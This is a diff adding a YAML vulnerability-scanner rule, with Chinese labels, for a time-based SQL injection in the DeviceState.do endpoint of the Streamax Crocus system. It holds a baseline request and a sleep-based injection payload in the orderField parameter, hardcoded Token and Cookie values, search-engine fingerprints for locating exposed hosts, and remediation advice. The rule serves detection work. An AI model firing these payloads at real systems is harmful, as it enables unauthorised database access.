@@ -1,0 +1,99 @@
+Id:
+VulnIde: 'vuln-Tss-0888-3'
+Name: '锐明技术Crocus系统 DeviceState.do SQL注入'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/DeviceState.do?Action=Query'
+    Headers: |-
+      Token: c3RyZWFtYXgyMDAyMDgxODoxNzI0MjkyODg4ODIwLjUxNA==
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Cookie: Saffron.U=VUlEPTEmVU49c3RyZWFtYXgyMDAyMDgxOCZHSUQ9MTcyNDI5Mjg4ODgyMC41MTQ3OSZSSUQ9MSZNPUJNYXAmSU5TPTE=
+    PostData: |-
+      PageSize=20&PageIndex=0&orderField=(select*from(select%201)a)
+      redirects: true
+      matchers-condition: and
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: POST
+    Url: '/DeviceState.do?Action=Query'
+    Headers: |-
+      Token: c3RyZWFtYXgyMDAyMDgxODoxNzI0MjkyODg4ODIwLjUxNA==
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Cookie: Saffron.U=VUlEPTEmVU49c3RyZWFtYXgyMDAyMDgxOCZHSUQ9MTcyNDI5Mjg4ODgyMC41MTQ3OSZSSUQ9MSZNPUJNYXAmSU5TPTE=
+    PostData: |-
+      PageSize=20&PageIndex=0&orderField=(select*from(select%20sleep(4))a)
+      redirects: true
+      matchers-condition: and
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 5000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】锐明技术Crocus系统 DeviceState.do SQL注入
+
+  id: Streamax_Crocus_DeviceState_SQLi
+
+  info:
+  name: Streamax_Crocus_DeviceState_SQLi
+  author: HK
+  severity: high
+  description: 锐明技术Crocus系统 DeviceState.do SQL注入
+  metadata:
+  max-request: 1
+  Fofa-query: body="/ThirdResource/respond/respond.min.js"
+  Quake-query: body="/ThirdResource/respond/respond.min.js"
+  Hunter-query: body="/ThirdResource/respond/respond.min.js"
+  verified: true
+
+  http:
+  - raw:
+  - |-
+  @timeout: 30s
+  POST /DeviceState.do?Action=Query HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/115.0.5790.171 Safari/537.36
+  Token: c3RyZWFtYXgyMDAyMDgxODoxNzI0MjkyODg4ODIwLjUxNA==
+  Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+  Cookie: Saffron.U=VUlEPTEmVU49c3RyZWFtYXgyMDAyMDgxOCZHSUQ9MTcyNDI5Mjg4ODgyMC41MTQ3OSZSSUQ9MSZNPUJNYXAmSU5TPTE=
+  Connection: close
+  Content-Length: 68
+
+  PageSize=20&PageIndex=0&orderField=(select*from(select%20sleep(4))a)
+
+  redirects: true
+  matchers-condition: and
+  matchers:
+  - type: dsl
+  dsl:
+  - 'duration >= 4'
+
+
+
+
+  Streamax_Crocus_DeviceState_SQLi.yaml
+  【判定依据（耗时基线）】第二步带延时 payload（`sleep(4)`），耗时 ≥ 第一步基线耗时 + 5000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-18400）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
